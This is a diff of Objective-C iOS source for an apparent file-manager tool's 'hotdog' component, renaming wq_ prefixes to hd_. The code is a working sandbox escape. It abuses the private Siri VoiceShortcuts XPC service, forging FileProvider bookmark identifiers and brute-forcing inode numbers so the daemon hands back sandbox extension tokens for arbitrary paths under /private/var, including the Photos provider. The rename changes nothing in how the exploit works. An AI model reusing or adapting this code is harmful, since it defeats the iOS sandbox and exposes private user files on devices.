-        wq_log(@"hotdog: Mobile Documents bookmark failed (%@ %ld)", docsError.domain, (long)docsError.code);
+        hd_log(@"hotdog: Mobile Documents bookmark failed (%@ %ld)", docsError.domain, (long)docsError.code);
     }
 
-    for (NSString *candidate in wq_hd_mobile_document_candidates()) {
-        if (wq_hd_carrier_from(candidate, outBM, outBlob)) return YES;
+    for (NSString *candidate in hd_mobile_document_candidates()) {
+        if (hd_carrier_from(candidate, outBM, outBlob)) return YES;
     }
-    if (wq_hd_scan_carrier_dir(docs, 2, outBM, outBlob)) {
-        wq_log(@"hotdog: carrier from a Mobile Documents child");
+    if (hd_scan_carrier_dir(docs, 2, outBM, outBlob)) {
+        hd_log(@"hotdog: carrier from a Mobile Documents child");
         return YES;
     }
-    if (wq_hd_file_provider_storage_carrier(outBM, outBlob)) return YES;
+    if (hd_file_provider_storage_carrier(outBM, outBlob)) return YES;
     return NO;
 }
 
 #endif
 
-static void wq_hd_install_carrier(NSData *bm, NSString *blob)
+static void hd_install_carrier(NSData *bm, NSString *blob)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     gCarrierBM = bm;
     gCarrierBlob = blob;
     gHDCarrierSearched = YES;
-    [NSUserDefaults.standardUserDefaults setObject:bm forKey:kWQHotdogCarrierPref];
+    [NSUserDefaults.standardUserDefaults setObject:bm forKey:kHDHotdogCarrierPref];
     [lock unlock];
-    wq_hd_clear_failures();
+    hd_clear_failures();
 }
 
 // Prefer the explicitly chosen/persisted carrier. Only when none exists, try
 // the automatic sources above. Unlike dispatch_once, this cache can be
 // replaced after a successful picker result even when the first lookup failed.
 #if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
-static BOOL wq_hd_carrier(NSData **outBM, NSString **outBlob)
+static BOOL hd_carrier(NSData **outBM, NSString **outBlob)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     if (gCarrierBM.length && gCarrierBlob.length) {
         if (outBM) *outBM = gCarrierBM;
@@ -706,7 +706,7 @@ static BOOL wq_hd_carrier(NSData **outBM, NSString **outBlob)
         return YES;
     }
     CFAbsoluteTime now = CFAbsoluteTimeGetCurrent();
-    if (gHDCarrierSearched && now - gHDLastCarrierAttempt < kWQHDCarrierSearchRetry) {
+    if (gHDCarrierSearched && now - gHDLastCarrierAttempt < kHDCarrierSearchRetry) {
         [lock unlock];
         return NO;
     }
@@ -716,21 +716,21 @@ static BOOL wq_hd_carrier(NSData **outBM, NSString **outBlob)
 
     NSData *bm = nil;
     NSString *blob = nil;
-    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kWQHotdogCarrierPref];
-    if (wq_hd_carrier_from_bookmark(saved, &bm, &blob)) {
-        wq_hd_install_carrier(bm, blob);
-        wq_log(@"hotdog: using saved FileProvider carrier");
+    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kHDHotdogCarrierPref];
+    if (hd_carrier_from_bookmark(saved, &bm, &blob)) {
+        hd_install_carrier(bm, blob);
+        hd_log(@"hotdog: using saved FileProvider carrier");
     } else {
-        if (saved) [NSUserDefaults.standardUserDefaults removeObjectForKey:kWQHotdogCarrierPref];
-        if (wq_hd_find_automatic_carrier(&bm, &blob)) {
-            wq_hd_install_carrier(bm, blob);
+        if (saved) [NSUserDefaults.standardUserDefaults removeObjectForKey:kHDHotdogCarrierPref];
+        if (hd_find_automatic_carrier(&bm, &blob)) {
+            hd_install_carrier(bm, blob);
         }
     }
     BOOL ok = bm.length && blob.length;
     if (!ok) {
         NSString *reason = @"no FileProvider carrier; choose a folder under On My iPhone in hotd0g Local Setup";
-        wq_log(@"hotdog: %@", reason);
-        wq_hd_set_status(reason);
+        hd_log(@"hotdog: %@", reason);
+        hd_set_status(reason);
     } else if (outBM && outBlob) {
         *outBM = bm;
         *outBlob = blob;
@@ -740,47 +740,47 @@ static BOOL wq_hd_carrier(NSData **outBM, NSString **outBlob)
 
 #endif
 
-BOOL wq_hotdog_set_carrier_url(NSURL *url)
+BOOL hd_set_carrier_url(NSURL *url)
 {
     if (!url.isFileURL) return NO;
     NSData *bm = nil;
     NSString *blob = nil;
-    if (!wq_hd_carrier_from_url(url, url.lastPathComponent ?: @"picked item", &bm, &blob)) return NO;
-    wq_hd_install_carrier(bm, blob);
-    wq_log(@"hotdog: local carrier saved (%lu bookmark bytes)", (unsigned long)bm.length);
+    if (!hd_carrier_from_url(url, url.lastPathComponent ?: @"picked item", &bm, &blob)) return NO;
+    hd_install_carrier(bm, blob);
+    hd_log(@"hotdog: local carrier saved (%lu bookmark bytes)", (unsigned long)bm.length);
     return YES;
 }
 
-BOOL wq_hotdog_has_carrier(void)
+BOOL hd_has_carrier(void)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     BOOL ready = gCarrierBM.length && gCarrierBlob.length;
     [lock unlock];
     if (ready) return YES;
-    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kWQHotdogCarrierPref];
-    if (wq_hd_carrier_from_bookmark(saved, NULL, NULL)) return YES;
-    // WQ Files' own Documents folder (shared in Files under On My iPhone).
+    NSData *saved = [NSUserDefaults.standardUserDefaults dataForKey:kHDHotdogCarrierPref];
+    if (hd_carrier_from_bookmark(saved, NULL, NULL)) return YES;
+    // HD Files' own Documents folder (shared in Files under On My iPhone).
     NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
     NSData *ownBM = nil;
-    if (ownDocs.length && wq_hd_bookmark_for(ownDocs, &ownBM, NULL) && wq_hd_carrier_from_bookmark(ownBM, NULL, NULL)) return YES;
+    if (ownDocs.length && hd_bookmark_for(ownDocs, &ownBM, NULL) && hd_carrier_from_bookmark(ownBM, NULL, NULL)) return YES;
     // A cheap look at the automatic sources: bookmark creation only, no XPC.
     // With iCloud Drive on, the Mobile Documents bookmark itself, or the
     // CloudDocs folder inside it, carries a FileProvider identifier even when
     // listing the folder is denied.
     NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
     NSData *docsBM = nil;
-    if (wq_hd_bookmark_for(docs, &docsBM, NULL) && wq_hd_carrier_from_bookmark(docsBM, NULL, NULL)) return YES;
+    if (hd_bookmark_for(docs, &docsBM, NULL) && hd_carrier_from_bookmark(docsBM, NULL, NULL)) return YES;
     NSData *cloudBM = nil;
-    if (wq_hd_bookmark_for([docs stringByAppendingPathComponent:@"com~apple~CloudDocs"], &cloudBM, NULL) &&
-        wq_hd_carrier_from_bookmark(cloudBM, NULL, NULL)) return YES;
+    if (hd_bookmark_for([docs stringByAppendingPathComponent:@"com~apple~CloudDocs"], &cloudBM, NULL) &&
+        hd_carrier_from_bookmark(cloudBM, NULL, NULL)) return YES;
     if ([[NSFileManager.defaultManager contentsOfDirectoryAtPath:docs error:NULL] count]) return YES;
     return NO;
 }
 
-void wq_hotdog_reset(void)
+void hd_reset(void)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     gHDConnected = NO;
     gHDServiceRefused = NO;
@@ -798,13 +798,13 @@ void wq_hotdog_reset(void)
 
 #if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
 
-typedef struct __SecTask *WQHDTaskRef;
-extern WQHDTaskRef SecTaskCreateFromSelf(CFAllocatorRef allocator);
-extern CFTypeRef SecTaskCopyValueForEntitlement(WQHDTaskRef task, CFStringRef entitlement, CFErrorRef *error);
+typedef struct __SecTask *HDTaskRef;
+extern HDTaskRef SecTaskCreateFromSelf(CFAllocatorRef allocator);
+extern CFTypeRef SecTaskCopyValueForEntitlement(HDTaskRef task, CFStringRef entitlement, CFErrorRef *error);
 
-static BOOL wq_hd_bool_entitlement(CFStringRef key)
+static BOOL hd_bool_entitlement(CFStringRef key)
 {
-    WQHDTaskRef task = SecTaskCreateFromSelf(kCFAllocatorDefault);
+    HDTaskRef task = SecTaskCreateFromSelf(kCFAllocatorDefault);
     if (!task) return NO;
     CFTypeRef value = SecTaskCopyValueForEntitlement(task, key, NULL);
     CFRelease(task);
@@ -814,13 +814,13 @@ static BOOL wq_hd_bool_entitlement(CFStringRef key)
     return on;
 }
 
-BOOL wq_hotdog_entitled(void)
+BOOL hd_entitled(void)
 {
-    return wq_hd_bool_entitlement(CFSTR("com.apple.developer.siri")) ||
-           wq_hd_bool_entitlement(CFSTR("get-task-allow"));
+    return hd_bool_entitlement(CFSTR("com.apple.developer.siri")) ||
+           hd_bool_entitlement(CFSTR("get-task-allow"));
 }
 
-static void wq_hd_load_frameworks(void)
+static void hd_load_frameworks(void)
 {
     // So the daemon's real VCVoiceShortcutManagerXPCInterface protocol is
     // defined in this process and the wire signature can't be ours to get
@@ -836,7 +836,7 @@ static void wq_hd_load_frameworks(void)
         (void)dlopen(frameworks[i], RTLD_NOW | RTLD_LOCAL);
 }
 
-static int wq_hd_mach_lookup_status(void)
+static int hd_mach_lookup_status(void)
 {
     typedef int (*sandbox_check_fn)(pid_t, const char *, int, ...);
     static sandbox_check_fn check;
@@ -847,18 +847,18 @@ static int wq_hd_mach_lookup_status(void)
     return check(getpid(), "mach-lookup", 2, "com.apple.siri.VoiceShortcuts.xpc");
 }
 
-static id<WQHDVoiceShortcuts> gProxy;
+static id<HDVoiceShortcuts> gProxy;
 static id gConnection;
 
-static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outURL, NSData **outScope,
+static BOOL hd_resolve_bookmark(NSData *bm, NSString **outURL, NSData **outScope,
                                    NSTimeInterval timeout, NSString **outError);
 
 // One probe connection, using the daemon's real protocol when available and
 // a local declaration otherwise. Returns the live connection and proxy only
 // after the daemon actually replied: a proxy object is never nil, so a bare
 // "remoteObjectProxy" is not evidence that the service is reachable.
-static BOOL wq_hd_probe_connection(BOOL useLocalProtocol, NSData *selfBM,
-                                   id *outConn, id<WQHDVoiceShortcuts> *outProxy,
+static BOOL hd_probe_connection(BOOL useLocalProtocol, NSData *selfBM,
+                                   id *outConn, id<HDVoiceShortcuts> *outProxy,
                                    NSString **outError, NSInteger *outCode)
 {
     Class connClass = NSClassFromString(@"NSXPCConnection");
@@ -867,15 +867,15 @@ static BOOL wq_hd_probe_connection(BOOL useLocalProtocol, NSData *selfBM,
         if (outError) *outError = @"NSXPCConnection unavailable";
         return NO;
     }
-    id<WQHDXPCConnection> conn = [(id<WQHDXPCConnection>)[connClass alloc]
+    id<HDXPCConnection> conn = [(id<HDXPCConnection>)[connClass alloc]
         initWithMachServiceName:@"com.apple.siri.VoiceShortcuts.xpc" options:0];
     if (!conn) {
         if (outError) *outError = @"could not open com.apple.siri.VoiceShortcuts.xpc";
         return NO;
     }
     Protocol *real = useLocalProtocol ? nil : NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
-    id<WQHDXPCInterface> iface = [(id<WQHDXPCInterface>)ifaceClass
-        interfaceWithProtocol:real ?: @protocol(WQHDVoiceShortcuts)];
+    id<HDXPCInterface> iface = [(id<HDXPCInterface>)ifaceClass
+        interfaceWithProtocol:real ?: @protocol(HDVoiceShortcuts)];
     if (!real) {
         Class wrapper = NSClassFromString(@"FPSandboxingURLWrapper");
         SEL resolve = @selector(resolveBookmarkData:completion:);
@@ -892,10 +892,10 @@ static BOOL wq_hd_probe_connection(BOOL useLocalProtocol, NSData *selfBM,
     // and "nil" was then taken to mean the current one.
     const void *identity = (__bridge const void *)(id)conn;
     [conn setInterruptionHandler:^{
-        wq_log(@"hotdog: VoiceShortcuts XPC interrupted");
+        hd_log(@"hotdog: VoiceShortcuts XPC interrupted");
     }];
     [conn setInvalidationHandler:^{
-        NSRecursiveLock *lock = wq_hd_lock();
+        NSRecursiveLock *lock = hd_lock();
         [lock lock];
         if ((__bridge const void *)gConnection == identity) {
             gProxy = nil;
@@ -903,14 +903,14 @@ static BOOL wq_hd_probe_connection(BOOL useLocalProtocol, NSData *selfBM,
             gHDConnected = NO;
         }
         [lock unlock];
-        wq_log(@"hotdog: VoiceShortcuts XPC invalidated");
+        hd_log(@"hotdog: VoiceShortcuts XPC invalidated");
     }];
     [conn resume];
 
     dispatch_semaphore_t sem = dispatch_semaphore_create(0);
     __block BOOL replied = NO;
     __block NSError *xpcError = nil;
-    id<WQHDVoiceShortcuts> proxy = [conn remoteObjectProxyWithErrorHandler:^(NSError *error) {
+    id<HDVoiceShortcuts> proxy = [conn remoteObjectProxyWithErrorHandler:^(NSError *error) {
         if (!xpcError) xpcError = error;
         dispatch_semaphore_signal(sem);
     }];
@@ -945,49 +945,49 @@ static BOOL wq_hd_probe_connection(BOOL useLocalProtocol, NSData *selfBM,
 // delay (a cold siriactionsd) and once more with the local protocol (the real
 // protocol can be absent on some releases). The result is remembered, so a
 // broken signature does not make every grant wait five seconds.
-static BOOL wq_hd_connect(NSString **outError)
+static BOOL hd_connect(NSString **outError)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     if (gHDConnected && gConnection && gProxy) {
         [lock unlock];
         return YES;
     }
     CFAbsoluteTime now = CFAbsoluteTimeGetCurrent();
-    if (gHDLastConnectFailure && now - gHDLastConnectFailure < kWQHDConnectRetry) {
+    if (gHDLastConnectFailure && now - gHDLastConnectFailure < kHDConnectRetry) {
         [lock unlock];
         return NO;
     }
     [lock unlock];
 
-    wq_hd_load_frameworks();
+    hd_load_frameworks();
     NSString *tmp = NSTemporaryDirectory() ?: NSHomeDirectory();
     NSData *selfBM = nil;
-    if (!wq_hd_bookmark_for(tmp, &selfBM, NULL) || !selfBM.length) {
-        wq_hd_set_status(@"connection failed: could not bookmark the app's own folder");
+    if (!hd_bookmark_for(tmp, &selfBM, NULL) || !selfBM.length) {
+        hd_set_status(@"connection failed: could not bookmark the app's own folder");
         if (outError) *outError = @"self bookmark failed";
         return NO;
     }
-    int mach = wq_hd_mach_lookup_status();
-    if (mach > 0) wq_log(@"hotdog: sandbox_check(mach-lookup com.apple.siri.VoiceShortcuts.xpc) = denied (%d)", mach);
+    int mach = hd_mach_lookup_status();
+    if (mach > 0) hd_log(@"hotdog: sandbox_check(mach-lookup com.apple.siri.VoiceShortcuts.xpc) = denied (%d)", mach);
 
     id conn = nil;
-    id<WQHDVoiceShortcuts> proxy = nil;
+    id<HDVoiceShortcuts> proxy = nil;
     NSString *error = nil;
     NSInteger code = 0;
-    BOOL ok = wq_hd_probe_connection(NO, selfBM, &conn, &proxy, &error, &code);
+    BOOL ok = hd_probe_connection(NO, selfBM, &conn, &proxy, &error, &code);
     if (!ok) {
         // A cold siriactionsd can interrupt the first connection (4097).
         usleep(code == 4097 ? 150000 : 300000);
-        ok = wq_hd_probe_connection(NO, selfBM, &conn, &proxy, &error, &code);
+        ok = hd_probe_connection(NO, selfBM, &conn, &proxy, &error, &code);
         // The real protocol can be missing or have a different reply shape on
         // an older release; the local declaration is the documented fallback.
-        if (!ok) ok = wq_hd_probe_connection(YES, selfBM, &conn, &proxy, &error, &code);
+        if (!ok) ok = hd_probe_connection(YES, selfBM, &conn, &proxy, &error, &code);
     }
 
     if (!ok) {
-        BOOL hasSiri = wq_hd_bool_entitlement(CFSTR("com.apple.developer.siri"));
-        BOOL hasDev = wq_hd_bool_entitlement(CFSTR("get-task-allow"));
+        BOOL hasSiri = hd_bool_entitlement(CFSTR("com.apple.developer.siri"));
+        BOOL hasDev = hd_bool_entitlement(CFSTR("get-task-allow"));
         BOOL hasProto = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil;
         // 4097: the connection was cut off. The service isn't running or
         // died; it isn't about the signature (iOS 16.4.1 connected with no
@@ -997,14 +997,14 @@ static BOOL wq_hd_connect(NSString **outError)
         NSString *detail = [NSString stringWithFormat:@"%@ [siri=%d dev=%d proto=%d sb=%d%@]",
                             error ?: @"VoiceShortcuts XPC failed", hasSiri ? 1 : 0, hasDev ? 1 : 0,
                             hasProto ? 1 : 0, mach, hint];
-        wq_log(@"hotdog: VoiceShortcuts XPC %@", detail);
-        // EPERM on WQ Files' own folder (seen on iOS 15.8.8 after many grants)
+        hd_log(@"hotdog: VoiceShortcuts XPC %@", detail);
+        // EPERM on HD Files' own folder (seen on iOS 15.8.8 after many grants)
         // or 4097, the connection cut off (iOS 16.5): either way the service
         // isn't working, and restarting the device restarts it.
         BOOL refused = ([error hasPrefix:@"NSPOSIXErrorDomain"] && code == EPERM) ||
                        ([error hasPrefix:@"NSCocoaErrorDomain"] && code == 4097);
-        if (refused) wq_log(@"hotdog: the Siri Shortcuts service isn't working; restarting the device (or, jailbroken, killing siriactionsd) restarts it");
-        wq_hd_set_status([@"connection failed: " stringByAppendingString:detail]);
+        if (refused) hd_log(@"hotdog: the Siri Shortcuts service isn't working; restarting the device (or, jailbroken, killing siriactionsd) restarts it");
+        hd_set_status([@"connection failed: " stringByAppendingString:detail]);
         if (outError) *outError = detail;
         [lock lock];
         gHDLastConnectFailure = CFAbsoluteTimeGetCurrent();
@@ -1021,13 +1021,13 @@ static BOOL wq_hd_connect(NSString **outError)
     gHDConnected = YES;
     gHDLastConnectFailure = 0;
     [lock unlock];
-    wq_log(@"hotdog: connected to VoiceShortcuts");
+    hd_log(@"hotdog: connected to VoiceShortcuts");
     return YES;
 }
 
 // One synchronous resolveBookmarkData: round trip. Returns the scope token
 // (the sandbox extension) and the path the daemon resolved to, or nil.
-static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outPath, NSData **outScope,
+static BOOL hd_resolve_bookmark(NSData *bm, NSString **outPath, NSData **outScope,
                                    NSTimeInterval timeout, NSString **outError)
 {
     if (outPath) *outPath = nil;
@@ -1036,10 +1036,10 @@ static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outPath, NSData **outS
         if (outError) *outError = @"empty bookmark";
         return NO;
     }
-    if (!wq_hd_connect(outError)) return NO;
-    NSRecursiveLock *lock = wq_hd_lock();
+    if (!hd_connect(outError)) return NO;
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
-    id<WQHDXPCConnection> connection = gConnection;
+    id<HDXPCConnection> connection = gConnection;
     [lock unlock];
     if (!connection) {
         if (outError) *outError = @"no VoiceShortcuts proxy";
@@ -1056,7 +1056,7 @@ static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outPath, NSData **outS
     // handler. The shared proxy's handler belonged to the connection probe,
     // so a service that died during this call was only noticed by timeout.
     __block NSError *connectionError = nil;
-    id<WQHDVoiceShortcuts> proxy = [connection remoteObjectProxyWithErrorHandler:^(NSError *error) {
+    id<HDVoiceShortcuts> proxy = [connection remoteObjectProxyWithErrorHandler:^(NSError *error) {
         connectionError = error;
         dispatch_semaphore_signal(sem);
     }];
@@ -1091,7 +1091,7 @@ static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outPath, NSData **outS
         // the connect retry delay make the following grants fail at once.
         NSString *reason = timedOut ? [NSString stringWithFormat:@"no reply within %.0f s", timeout]
             : [NSString stringWithFormat:@"%@ %ld", connectionError.domain, (long)connectionError.code];
-        wq_log(@"hotdog: resolveBookmarkData failed (%@); dropping the connection", reason);
+        hd_log(@"hotdog: resolveBookmarkData failed (%@); dropping the connection", reason);
         [lock lock];
         if ((id)gConnection == (id)connection) {
             gProxy = nil;
@@ -1105,14 +1105,14 @@ static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outPath, NSData **outS
             gHDServiceRefused = YES;
         [lock unlock];
         [connection invalidate];
-        wq_hd_set_status([@"connection lost: " stringByAppendingString:reason]);
+        hd_set_status([@"connection lost: " stringByAppendingString:reason]);
         if (outError) *outError = timedOut ? @"resolveBookmarkData got no reply" : reason;
         return NO;
     }
     // The wrapper can carry two more extensions (a promised file, the original
     // document); consume them so the grant is complete.
-    if (promiseScope.length) wq_hd_hold_extra(wq_hd_consume_scope(promiseScope), @"promised file");
-    if (originalScope.length) wq_hd_hold_extra(wq_hd_consume_scope(originalScope), @"original document");
+    if (promiseScope.length) hd_hold_extra(hd_consume_scope(promiseScope), @"promised file");
+    if (originalScope.length) hd_hold_extra(hd_consume_scope(originalScope), @"original document");
     if (!scope.length) {
         NSString *reason = kvcError.length ? kvcError
             : resolveError ? [NSString stringWithFormat:@"%@ %ld", resolveError.domain, (long)resolveError.code]
@@ -1127,19 +1127,19 @@ static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outPath, NSData **outS
 
 // Forge "fp:/<blob>/<provider>/<domain>/<item>", resolve it and consume the
 // token. Returns the handle (>= 0) and the resolved path, or a negative code.
-static int64_t wq_hd_resolve_item(NSString *provider, NSString *domain, NSString *item, NSString **outPath)
+static int64_t hd_resolve_item(NSString *provider, NSString *domain, NSString *item, NSString **outPath)
 {
     if (outPath) *outPath = nil;
     NSData *carrier = nil;
     NSString *blob = nil;
-    if (!wq_hd_carrier(&carrier, &blob)) return -4;
+    if (!hd_carrier(&carrier, &blob)) return -4;
     NSString *fpid = [NSString stringWithFormat:@"fp:/%@/%@/%@/%@", blob, provider, domain ?: @"", item];
-    NSData *forged = wq_bm_rebuild(carrier, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101);
+    NSData *forged = hd_bm_rebuild(carrier, 0x2070, [fpid dataUsingEncoding:NSUTF8StringEncoding], 0x0101);
     if (!forged) return -4;
     NSString *resolved = nil;
     NSData *scope = nil;
-    if (!wq_hd_resolve_bookmark(forged, &resolved, &scope, 8.0, NULL)) return -4;
-    int64_t handle = wq_hd_consume_scope(scope);
+    if (!hd_resolve_bookmark(forged, &resolved, &scope, 8.0, NULL)) return -4;
+    int64_t handle = hd_consume_scope(scope);
     if (handle < 0) return -5;
     if (outPath) *outPath = resolved;
     return handle;
@@ -1150,12 +1150,12 @@ static NSMutableDictionary<NSString *, NSNumber *> *gHDKnownInodes;
 // LocalStorage resolves fid=<inode>. The inode comes from lstat when the
 // path's metadata is readable; otherwise walk down from the data-volume home,
 // granting each directory so the next component can be listed.
-static unsigned long long wq_hd_inode(NSString *path)
+static unsigned long long hd_inode(NSString *path)
 {
     struct stat st;
     if (lstat(path.fileSystemRepresentation, &st) == 0 && st.st_ino) return st.st_ino;
 
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     if (!gHDKnownInodes) gHDKnownInodes = [NSMutableDictionary new];
     NSNumber *known = gHDKnownInodes[path];
@@ -1170,7 +1170,7 @@ static unsigned long long wq_hd_inode(NSString *path)
     // then fails fast and the caller falls back (worse_query, or the picker).
     CFAbsoluteTime inodeDeadline = CFAbsoluteTimeGetCurrent() + 8.0;
     for (NSString *boot in @[@"/private/var/mobile", @"/private/var"]) {
-        if (!wq_hd_under(path, boot)) continue;
+        if (!hd_under(path, boot)) continue;
         NSNumber *rootKnown = nil;
         [lock lock];
         rootKnown = gHDKnownInodes[boot];
@@ -1191,15 +1191,15 @@ static unsigned long long wq_hd_inode(NSString *path)
         }
         for (unsigned long long i = 1; i <= 512; i++) {
             if (CFAbsoluteTimeGetCurrent() > inodeDeadline) {
-                wq_log(@"hotdog: inode search for %@ gave up after the time budget (daemon too slow)", boot);
+                hd_log(@"hotdog: inode search for %@ gave up after the time budget (daemon too slow)", boot);
                 break;
             }
             NSString *resolved = nil;
-            int64_t handle = wq_hd_resolve_item(kLocalStorageProvider, @"",
+            int64_t handle = hd_resolve_item(kLocalStorageProvider, @"",
                                                 [NSString stringWithFormat:@"fid=%llu", i], &resolved);
             if (handle < 0) continue;
-            BOOL match = [wq_hd_norm(resolved ?: @"") isEqualToString:boot];
-            wq_hd_release(handle);
+            BOOL match = [hd_norm(resolved ?: @"") isEqualToString:boot];
+            hd_release(handle);
             if (match) {
                 curIno = i;
                 curPath = boot;
@@ -1236,18 +1236,18 @@ static unsigned long long wq_hd_inode(NSString *path)
             continue;
         }
         NSString *ignored = nil;
-        int64_t parent = wq_hd_resolve_item(kLocalStorageProvider, @"",
+        int64_t parent = hd_resolve_item(kLocalStorageProvider, @"",
                                             [NSString stringWithFormat:@"fid=%llu", curIno], &ignored);
         if (parent < 0) return 0;
         DIR *d = opendir(curPath.fileSystemRepresentation);
-        if (!d) { wq_hd_release(parent); return 0; }
+        if (!d) { hd_release(parent); return 0; }
         unsigned long long next = 0;
         struct dirent *e;
         while ((e = readdir(d))) {
             if (!strcmp(e->d_name, want.fileSystemRepresentation)) { next = e->d_ino; break; }
         }
         closedir(d);
-        wq_hd_release(parent);
+        hd_release(parent);
         if (!next) return 0;
         curIno = next;
         curPath = nextPath;
@@ -1258,46 +1258,46 @@ static unsigned long long wq_hd_inode(NSString *path)
     return curIno;
 }
 
-static int64_t wq_hd_try_photos(NSString *canonical, NSString **outError)
+static int64_t hd_try_photos(NSString *canonical, NSString **outError)
 {
-    NSString *item = wq_hd_photos_item(canonical);
+    NSString *item = hd_photos_item(canonical);
     if (!item) {
         if (outError) *outError = @"not a Pictures/Containers path";
         return -1;
     }
-    int64_t handle = wq_hd_resolve_item(kPhotosProvider, @"", item, NULL);
+    int64_t handle = hd_resolve_item(kPhotosProvider, @"", item, NULL);
     if (handle < 0) {
         if (outError) *outError = @"PhotosFileProvider refused";
         return handle;
     }
-    if (!wq_hd_openable(canonical)) {
+    if (!hd_openable(canonical)) {
         if (outError) *outError = @"token didn't open the path";
-        wq_hd_release(handle);
+        hd_release(handle);
         return -5;
     }
     return handle;
 }
 
-static int64_t wq_hd_try_fid(NSString *canonical, NSString **outError)
+static int64_t hd_try_fid(NSString *canonical, NSString **outError)
 {
-    if (!wq_hotdog_supports(canonical)) {
+    if (!hd_supports(canonical)) {
         if (outError) *outError = @"unsupported path";
         return -1;
     }
-    unsigned long long ino = wq_hd_inode(canonical);
+    unsigned long long ino = hd_inode(canonical);
     if (!ino) {
         if (outError) *outError = @"inode unknown";
         return -3;
     }
-    int64_t handle = wq_hd_resolve_item(kLocalStorageProvider, @"",
+    int64_t handle = hd_resolve_item(kLocalStorageProvider, @"",
                                         [NSString stringWithFormat:@"fid=%llu", ino], NULL);
     if (handle < 0) {
         if (outError) *outError = [NSString stringWithFormat:@"LocalStorage fid=%llu refused", ino];
         return handle;
     }
-    if (!wq_hd_openable(canonical)) {
+    if (!hd_openable(canonical)) {
         if (outError) *outError = [NSString stringWithFormat:@"fid=%llu token didn't open the path", ino];
-        wq_hd_release(handle);
+        hd_release(handle);
         return -5;
     }
     return handle;
@@ -1305,91 +1305,91 @@ static int64_t wq_hd_try_fid(NSString *canonical, NSString **outError)
 
 // The daemon can resolve a plain bookmark of a path it can reach even when we
 // cannot make a FileProvider identifier for it.
-static int64_t wq_hd_try_plain(NSString *canonical, NSString **outError)
+static int64_t hd_try_plain(NSString *canonical, NSString **outError)
 {
     NSData *bm = nil;
     NSError *e = nil;
-    if (!wq_hd_bookmark_for(canonical, &bm, &e) || !bm.length) {
+    if (!hd_bookmark_for(canonical, &bm, &e) || !bm.length) {
         if (outError) *outError = [NSString stringWithFormat:@"bookmark failed (%@ %ld)", e.domain, (long)e.code];
         return -4;
     }
     NSData *scope = nil;
     NSString *path = nil;
-    if (!wq_hd_resolve_bookmark(bm, &path, &scope, 8.0, outError)) return -4;
-    int64_t handle = wq_hd_consume_scope(scope);
+    if (!hd_resolve_bookmark(bm, &path, &scope, 8.0, outError)) return -4;
+    int64_t handle = hd_consume_scope(scope);
     if (handle < 0) {
         if (outError) *outError = @"token could not be consumed";
         return -5;
     }
-    if (!wq_hd_openable(canonical)) {
+    if (!hd_openable(canonical)) {
         if (outError) *outError = @"plain bookmark token didn't open the path";
-        wq_hd_release(handle);
+        hd_release(handle);
         return -5;
     }
     return handle;
 }
 
-BOOL wq_hotdog_service_refused(void)
+BOOL hd_service_refused(void)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     BOOL refused = gHDServiceRefused;
     [lock unlock];
     return refused;
 }
 
-WQHotdogServiceState wq_hotdog_probe_service(NSTimeInterval *seconds, NSString **detail)
+HDHotdogServiceState hd_probe_service(NSTimeInterval *seconds, NSString **detail)
 {
     if (seconds) *seconds = 0;
     if (detail) *detail = nil;
-    wq_hd_load_frameworks();
+    hd_load_frameworks();
     NSData *selfBM = nil;
-    if (!wq_hd_bookmark_for(NSTemporaryDirectory() ?: NSHomeDirectory(), &selfBM, NULL) || !selfBM.length) {
+    if (!hd_bookmark_for(NSTemporaryDirectory() ?: NSHomeDirectory(), &selfBM, NULL) || !selfBM.length) {
         if (detail) *detail = @"could not bookmark the app's own folder";
-        return WQHotdogServiceUnknown;
+        return HDHotdogServiceUnknown;
     }
     CFAbsoluteTime start = CFAbsoluteTimeGetCurrent();
     id connection = nil;
     NSString *error = nil;
     NSInteger code = 0;
     // A connection of its own, closed again: the one grants use is untouched.
-    BOOL ok = wq_hd_probe_connection(NO, selfBM, &connection, NULL, &error, &code);
+    BOOL ok = hd_probe_connection(NO, selfBM, &connection, NULL, &error, &code);
     // Not after a timeout: a second three-second wait says nothing new.
-    if (!ok && code != -1001) ok = wq_hd_probe_connection(YES, selfBM, &connection, NULL, &error, &code);
+    if (!ok && code != -1001) ok = hd_probe_connection(YES, selfBM, &connection, NULL, &error, &code);
     if (seconds) *seconds = CFAbsoluteTimeGetCurrent() - start;
     if (ok) {
-        [(id<WQHDXPCConnection>)connection invalidate];
-        return WQHotdogServiceAnswering;
+        [(id<HDXPCConnection>)connection invalidate];
+        return HDHotdogServiceAnswering;
     }
     if (detail) *detail = error;
-    if (code == -1001) return WQHotdogServiceNotAnswering;
-    if ([error hasPrefix:@"NSCocoaErrorDomain"] && (code == 4097 || code == 4099)) return WQHotdogServiceNotRunning;
